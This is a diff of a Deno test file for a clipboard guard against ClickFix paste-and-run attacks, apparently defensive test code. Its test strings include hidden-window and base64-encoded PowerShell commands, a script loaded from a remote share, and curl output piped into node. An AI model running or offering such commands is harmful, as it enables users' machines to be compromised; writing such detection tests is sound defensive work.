@@ -57,7 +57,7 @@ Deno.test("clipboard guard: closes ClickFix bypasses (PowerShell, LOLBins/cmd, m
     `power·shell -e·nc:${b64}`,
     `power·shell -w:hid·den -c "St·art-Pro·cess ca·lc"`,
     `power·shell -w:1 -c "St·art-Pro·cess ca·lc"`,
-    `power·shell -f:\\\\2·03.0.1·13.5\\sh·are\\a.p·s1`,
+    `power·shell -f:\\\\203.0.113.5\\sh·are\\a.p·s1`,
     `power·shell -e·nc "${b64}"`,
     `power·shell -w "hid·den" -c "St·art-Pro·cess ca·lc"`,
     `power·shell${pad250} -e·nc ${b64}`,
@@ -106,7 +106,7 @@ Deno.test("clipboard guard: closes ClickFix bypasses (PowerShell, LOLBins/cmd, m
     "cu·rl -s ht·tps://a·pi.exa·mple.te·st | no·de -e \"con·sole.l·og(1)\"",
     "ec·ho m^s^h·ta is ju·st te·xt",
     "cu·rl -o /t·mp/da·ta.js·on ht·tps://exa·mple.te·st/da·ta.js·on && ls /t·mp/da·ta.js·on",
-    "power·shell -c \"pi·ng -n 1 -w 1 1·92.0.2.1\"",
+    "power·shell -c \"pi·ng -n 1 -w 1 192.0.2.1\"",
     "c·md /r ec·ho he·llo",
     "wg·et -O $e·nv:TE·MP\\a.z·ip ht·tps://exa·mple.te·st/a.z·ip",
   ];
